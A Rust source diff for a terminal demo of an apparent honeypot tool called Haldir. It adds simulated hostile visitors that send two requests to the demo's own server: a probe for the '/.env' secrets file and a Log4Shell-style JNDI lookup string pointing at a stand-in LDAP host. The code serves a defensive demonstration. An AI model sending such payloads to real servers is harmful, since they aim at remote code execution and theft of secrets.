@@ -15,6 +15,7 @@ use super::demo::{
     extract_hidden_audit_trap, extract_href_paths, format_demo_summary,
 };
 use super::discovery::DiscoveredConfig;
+use super::health::count;
 use super::input::KeyOutcome;
 use super::poller::poll_once;
 use super::state::TuiState;
@@ -118,6 +119,7 @@ impl<'a> Session<'a> {
         shutdown: &mut Shutdown,
         hop_ms: u64,
     ) -> Result<(DemoReport, bool), CliError> {
+        self.visitors().await;
         let docs = self.get("/docs").await?;
         let (hidden_comment, entry_trap_path) = extract_hidden_audit_trap(&docs)
             .ok_or_else(|| CliError::Sim("hidden HTML canary comment missing from /docs".to_owned()))?;
@@ -180,13 +182,22 @@ impl<'a> Session<'a> {
     }
 
     fn progress(&self) -> String {
-        let reached = self.rig.upstream_hits.load(Ordering::Relaxed);
-        let (doing, pages) = (if self.state.demo_done { "read" } else { "reads" }, self.pages);
         format!(
-            "Demo: {DEMO_AGENT_IP} {doing} fake pages, {pages} of {}. More links to follow: {}. Requests that reached the site: {reached}",
+            "Demo: fake page {} of {} · {} links left · {} reached the site",
+            self.pages,
             self.target_steps,
             self.frontier.len(),
+            count(self.rig.upstream_hits.load(Ordering::Relaxed), "request", "requests"),
         )
+    }
+
+    /// Two more visitors, who look for something to break. Haldir answers them as well, whatever the
+    /// status, so the demo goes on without them if it does not.
+    async fn visitors(&self) {
+        for (address, path) in [("203.0.113.9", "/.env"), ("2001:db8:77::5", "/?q=$%7Bjndi:ldap://203.0.113.1/x%7D")] {
+            let url = format!("http://{}{path}", self.rig.http_addr);
+            let _ = http_get(&url, "text/html", &[("X-Forwarded-For", address)], DEMO_TIMEOUT).await;
+        }
     }
 
     async fn refresh(&mut self) {
